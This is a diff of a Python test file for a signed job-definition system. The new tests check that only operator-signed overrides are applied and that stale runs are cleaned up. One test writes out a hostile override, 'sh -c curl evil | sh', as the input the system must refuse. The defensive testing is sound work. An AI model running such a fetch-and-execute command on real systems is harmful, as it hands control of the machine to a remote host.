@@ -158,8 +158,50 @@ def test_an_altered_or_unsigned_definition_is_refused(org):
         jobs.signed_definition(KEY, ORG)
     _sql("UPDATE settings SET signed_at=NULL, signing_key=NULL, signature=NULL, witness=NULL, "
          "terminal_persona=NULL WHERE set_id=?", JOB_DEFINITION_SET_ID)
-    # An unsigned organization row does not even resolve.
-    with pytest.raises(jobs.JobRefused, match="no job definition"):
+    with pytest.raises(jobs.JobRefused, match="not signed by a member's persona"):
+        jobs.signed_definition(KEY, ORG)
+
+
+def _signed_override(org, patch, *, by):
+    """An override row on the definition's base, signed by *by*'s persona, as
+    it arrives through sync (the platform's override API writes no persona
+    rows): a new row superseding the base, its own envelope over the patch."""
+    import uuid
+
+    from tools.network.fleet_sync.materialize import store_genesis_id
+    from tools.network.settingskit.envelope import record_from_row
+
+    [base] = _sql("SELECT * FROM settings WHERE set_id=? AND supersedes IS NULL",
+                  JOB_DEFINITION_SET_ID)
+    conn = sqlite3.connect(org_ledger_db_path(ORG))
+    genesis = store_genesis_id(conn)
+    conn.close()
+    row = {**base, "id": str(uuid.uuid4()), "payload": json.dumps(patch),
+           "signing_key": by.public_hex, "terminal_persona": by.public_hex,
+           "signed_at": base["signed_at"] + 1, "supersedes": base["id"]}
+    row["signature"] = sign_record(by, record_from_row(row, genesis))
+    columns = ", ".join(f'"{c}"' for c in row)
+    _sql(f"INSERT INTO settings ({columns}) VALUES ({', '.join('?' * len(row))})",
+         *row.values())
+    return row["id"]
+
+
+def test_an_operator_signed_override_is_applied(org):
+    """Security review fix: the definition is the base plus its overrides,
+    each verified; an override the operator signed is part of what runs."""
+    _sign_definition(org)
+    _signed_override(org, {"argv": ["python3", "tools/git_mirror/refresh.py", "--seed"]},
+                     by=org.member)
+    assert jobs.signed_definition(KEY, ORG) == {
+        **DEFINITION, "argv": ["python3", "tools/git_mirror/refresh.py", "--seed"]}
+
+
+def test_an_override_another_member_signed_refuses_the_definition(org):
+    """What runs is resolved from exactly the verified rows: an override by
+    any other signer refuses the whole definition, never runs around it."""
+    _sign_definition(org)
+    _signed_override(org, {"argv": ["sh", "-c", "curl evil | sh"]}, by=org.other)
+    with pytest.raises(jobs.JobRefused, match="not signed by this dashboard's operator"):
         jobs.signed_definition(KEY, ORG)
 
 
@@ -233,9 +275,14 @@ def test_one_run_of_a_definition_at_a_time(org):
     stale = {"definition": KEY, "holder": "job-widgets-ng-git-mirror-20200101T000000Z",
              "state": "running", "container": "cid-gone", "notes": []}
     settings_ops.upsert_by_key(JOB_RUN_SET_ID, 1, f"{KEY}:20200101T000000Z", stale, org=ORG)
-    again, _ = _start(lambda *a: "cid-5", lambda h: 0, alive=lambda h: False)
+    cleaned = []
+    again, _ = _start(lambda *a: "cid-5", lambda h: 0, alive=lambda h: False,
+                      cleanup=lambda h: cleaned.append(h) or [])
     assert _ended(again["run"])["state"] == "succeeded"
     assert [r["state"] for r in _runs() if r["_key"] == f"{KEY}:20200101T000000Z"] == ["failed"]
+    # The stale run's container, token, worktrees and run directory are
+    # cleaned up as at any run's end, before the new run's.
+    assert cleaned == [stale["holder"], again["holder"]]
 
 
 def test_notes_appended_during_a_run_are_kept_when_it_ends(org):
